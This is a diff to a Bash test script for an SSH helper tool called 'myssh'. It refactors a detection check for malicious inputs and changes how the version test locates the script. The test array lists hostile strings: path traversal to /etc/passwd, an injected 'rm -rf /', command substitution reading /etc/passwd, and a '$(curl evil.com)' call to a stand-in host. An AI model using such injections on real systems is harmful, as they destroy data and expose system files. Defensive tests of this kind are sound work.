@@ -160,17 +160,34 @@ test_security_features() {
     log "开始测试安全功能"
     
     # 测试输入验证
-    malicious_inputs=(
+    # 使用局部变量避免意外修改
+    local malicious_inputs=(
         "../../../etc/passwd"
         "test|rm -rf /"
         "test;\$(cat /etc/passwd)"
-        "test`whoami`"
+        "test\`whoami\`"
         "test\$(curl evil.com)"
     )
-    
+
+    # 验证数组内容
+    log "恶意输入测试数组包含 ${#malicious_inputs[@]} 个测试用例"
+
     for input in "${malicious_inputs[@]}"; do
-        # 基本的安全检查
-        if [[ "$input" =~ \.\./\.\./\.\. ]] || [[ "$input" =~ rm\ -rf ]] || [[ "$input" =~ \$\( ]] || [[ "$input" =~ `.*` ]]; then
+        # 基本的安全检查 - 修复正则表达式兼容性问题
+        local is_malicious=0
+
+        # 检查路径遍历攻击
+        if [[ "$input" =~ \.\./\.\./\.\. ]]; then
+            is_malicious=1
+        # 检查 rm 命令
+        elif [[ "$input" =~ rm\ -rf ]]; then
+            is_malicious=1
+        # 检查命令替换 - 使用更安全的检测方式
+        elif [[ "$input" == *'$('* ]] || [[ "$input" == *'`'* ]]; then
+            is_malicious=1
+        fi
+
+        if [[ $is_malicious -eq 1 ]]; then
             record_result "PASS" "恶意输入检测测试通过: $input"
         else
             record_result "FAIL" "恶意输入检测测试失败: $input"
@@ -201,11 +218,12 @@ test_update_functionality() {
     log "开始测试更新功能"
     
     # 测试版本检查功能
-    if command -v myssh >/dev/null 2>&1; then
-        local current_version=$(myssh --version 2>/dev/null | head -1 | grep -o 'v[0-9]\+\.[0-9]\+\.[0-9]\+' || echo "v0.1.1")
+    local myssh_script="$PROJECT_DIR/src/myssh"
+    if [[ -f "$myssh_script" ]]; then
+        local current_version=$(bash "$myssh_script" --version 2>/dev/null | head -1 | grep -o 'v[0-9]\+\.[0-9]\+\.[0-9]\+' || echo "v0.1.1")
         record_result "PASS" "当前版本检查: $current_version"
     else
-        record_result "FAIL" "myssh 命令不可用"
+        record_result "FAIL" "开发环境myssh脚本不可用: $myssh_script"
     fi
     
     # 测试更新参数解析
